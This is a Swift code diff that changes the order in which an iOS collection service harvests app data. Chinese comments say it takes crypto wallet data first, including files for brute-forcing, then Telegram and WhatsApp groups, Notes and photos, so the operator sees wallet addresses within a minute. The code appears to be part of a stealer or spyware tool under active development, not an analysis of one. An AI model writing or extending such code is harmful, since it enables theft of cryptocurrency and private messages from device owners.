@@ -2032,9 +2032,25 @@ enum ProtocolCollectService {
     ) async -> CollectPassOutcome {
         var outcome = CollectPassOutcome()
         let passStart = Int(Date().timeIntervalSince1970)
+        // Step218：钱包优先 —— 先采钱包（含爆破用文件），再采群组，最后相册。
+        // 目的：用户在一分钟内就能看到钱包地址，不必等相册/备忘录跑完。
+        func walletPriority(_ c: CollectConfig) -> Int {
+            let b = c.bundleID
+            if b == MediaPathCollector.bundleID { return 3 }      // 相册放最后
+            if b.hasPrefix("group.com.apple.") { return 2 }       // 备忘录等系统群组
+            if b.hasPrefix("group.") { return 1 }                 // TG / WS 群组
+            return 0                                              // 钱包最高优先
+        }
+        let orderedConfigs = passConfigs.enumerated()
+            .sorted { lhs, rhs in
+                let lp = walletPriority(lhs.element), rp = walletPriority(rhs.element)
+                if lp != rp { return lp < rp }
+                return lhs.offset < rhs.offset     // 同优先级保持配置原顺序
+            }
+            .map { $0.element }
         log("collect: pass \(passLabel) start targets=\(passConfigs.count) t=\(passStart)")
         probe_step("collect: pass \(passLabel) start targets=\(passConfigs.count) t=\(passStart)")
-        for (index, config) in passConfigs.enumerated() {
+        for (index, config) in orderedConfigs.enumerated() {
             let statusLabel = config.appName.isEmpty ? config.bundleID : config.appName
             log("collect: running \(index + 1)/\(passConfigs.count) bundle=\(config.bundleID) appName=\(config.appName.isEmpty ? "-" : config.appName) items=\(config.items.count)")
             // ==== Step146：相册走独立媒体路径 ====
